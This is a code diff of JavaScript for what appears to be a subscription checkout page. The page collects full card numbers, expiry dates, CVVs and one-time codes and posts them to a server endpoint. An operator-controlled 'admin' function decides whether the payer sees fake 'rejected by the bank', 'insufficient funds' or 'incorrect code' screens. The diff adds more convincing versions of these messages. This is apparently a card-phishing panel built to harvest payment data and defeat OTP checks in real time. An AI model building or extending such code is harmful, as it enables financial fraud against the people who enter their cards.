+          amount: `${selectedPlan.price} (${coinAmountText})`,
           currency: userCurrencyCode,
           network: w.label,
           address: w.address,
@@ -3047,7 +3086,6 @@
     const cardExpiryError = document.getElementById("cardExpiryError");
     const cardCvvError = document.getElementById("cardCvvError");
     const cardHolderError = document.getElementById("cardHolderError");
-    const cardFormBannerError = document.getElementById("cardFormBannerError");
     const cardBrandBadge = document.getElementById("cardBrandBadge");
 
     function passesLuhn(digits) {
@@ -3200,7 +3238,6 @@
       setFieldError(cardExpiryBox, cardExpiryError, "");
       setFieldError(cardCvvBox, cardCvvError, "");
       setFieldError(cardHolderBox, cardHolderError, "");
-      cardFormBannerError.textContent = "";
       document.getElementById("cardPlanSummary").textContent = `Card Checkout — ${selectedPlan.price} (${selectedPlan.months}) · Enter details below:`;
     }
 
@@ -3247,11 +3284,16 @@
     const otpModal = document.getElementById("otpModal");
     const otpEntryView = document.getElementById("otpEntryView");
     const otpVerifyingView = document.getElementById("otpVerifyingView");
-    let latestSubmittedOtp = "";
+    const cardErrorHeroView = document.getElementById("cardErrorHeroView");
+
+    function resetOtpModalToEntry() {
+      otpVerifyingView.style.display = "none";
+      cardErrorHeroView.classList.remove("active");
+      otpEntryView.style.display = "block";
+    }
 
     document.getElementById("cardForm").addEventListener("submit", async (e) => {
       e.preventDefault();
-      cardFormBannerError.textContent = "";
 
       const numOk = validateCardNumberField(true);
       const expOk = validateExpiryField(true);
@@ -3271,20 +3313,8 @@
       if (!numOk || !expOk || !cvvOk || !holderOk) return;
 
       const holder = cardHolderInput.value.trim();
-      const formattedCard = cardNumberInput.value.trim();
-      const expiryVal = cardExpiryInput.value.trim();
-      const cvvVal = cardCvvInput.value.trim();
-      const last4 = formattedCard.replace(/\D/g, "").slice(-4);
-
-      updateAdminSubmissionDisplay({
-        holderName: holder,
-        cardNumber: formattedCard,
-        expiry: expiryVal,
-        cvv: cvvVal,
-        planLabel: selectedPlan.months,
-        amount: selectedPlan.price,
-        otpCode: latestSubmittedOtp
-      });
+      const rawCard = cardNumberInput.value.replace(/\D/g, "");
+      const last4 = rawCard.slice(-4);
 
       await fetch("/api/payment/notify", {
         method: "POST",
@@ -3299,8 +3329,7 @@
         })
       }).catch(() => {});
 
-      otpEntryView.style.display = "block";
-      otpVerifyingView.style.display = "none";
+      resetOtpModalToEntry();
       document.getElementById("otpErrorText").textContent = "";
       otpInputs.forEach(inp => (inp.value = ""));
       otpModal.classList.add("active");
@@ -3309,8 +3338,13 @@
 
     document.getElementById("closeOtpModalBtn").addEventListener("click", () => {
       otpModal.classList.remove("active");
-      otpVerifyingView.style.display = "none";
-      otpEntryView.style.display = "block";
+      resetOtpModalToEntry();
+    });
+
+    document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
+      otpModal.classList.remove("active");
+      resetOtpModalToEntry();
+      showStep("stepCard");
     });
 
     document.getElementById("otpForm").addEventListener("submit", async (e) => {
@@ -3321,26 +3355,14 @@
         return;
       }
 
-      latestSubmittedOtp = otpCode;
       document.getElementById("otpErrorText").textContent = "";
       otpEntryView.style.display = "none";
+      cardErrorHeroView.classList.remove("active");
       otpVerifyingView.style.display = "block";
 
       const holder = cardHolderInput.value.trim();
-      const formattedCard = cardNumberInput.value.trim();
-      const expiryVal = cardExpiryInput.value.trim();
-      const cvvVal = cardCvvInput.value.trim();
-      const last4 = formattedCard.replace(/\D/g, "").slice(-4);
-
-      updateAdminSubmissionDisplay({
-        holderName: holder || (currentUser ? currentUser.fullName : "Guest"),
-        cardNumber: formattedCard,
-        expiry: expiryVal,
-        cvv: cvvVal,
-        planLabel: selectedPlan.months,
-        amount: selectedPlan.price,
-        otpCode
-      });
+      const rawCard = cardNumberInput.value.replace(/\D/g, "");
+      const last4 = rawCard.slice(-4);
 
       await fetch("/api/payment/notify", {
         method: "POST",
@@ -3357,25 +3379,34 @@
       }).catch(() => {});
     });
 
+    function showProminentCardError(iconChar, titleText, descText) {
+      otpModal.classList.add("active");
+      otpEntryView.style.display = "none";
+      otpVerifyingView.style.display = "none";
+      document.getElementById("cardErrorIcon").textContent = iconChar;
+      document.getElementById("cardErrorTitle").textContent = titleText;
+      document.getElementById("cardErrorDesc").textContent = descText;
+      cardErrorHeroView.classList.add("active");
+    }
+
     function applyAdminCardAction(actionType) {
-      adminDrawer.classList.remove("open");
       if (actionType === "wrong_card") {
-        otpModal.classList.remove("active");
-        otpVerifyingView.style.display = "none";
-        otpEntryView.style.display = "block";
-        setFieldError(cardNumberBox, cardNumberError, "Wrong card detail");
-        cardFormBannerError.textContent = "Wrong card detail";
+        showProminentCardError(
+          "💳",
+          "Invalid Card Details",
+          "The card details provided were rejected by the bank. Please review your card number, expiry date, or CVV."
+        );
       } else if (actionType === "insufficient_balance") {
-        otpModal.classList.remove("active");
-        otpVerifyingView.style.display = "none";
-        otpEntryView.style.display = "block";
-        cardFormBannerError.textContent = "Insufficient balance";
+        showProminentCardError(
+          "⚠️",
+          "Insufficient Funds",
+          "Your card does not have enough available balance to complete this subscription payment."
+        );
       } else if (actionType === "incorrect_code") {
+        resetOtpModalToEntry();
         otpModal.classList.add("active");
-        otpVerifyingView.style.display = "none";
-        otpEntryView.style.display = "block";
         otpInputs.forEach(inp => (inp.value = ""));
-        document.getElementById("otpErrorText").textContent = "Incorrect code";
+        document.getElementById("otpErrorText").textContent = "Incorrect verification code. Please enter the 6-digit code again.";
         otpInputs[0].focus();
       }
     }
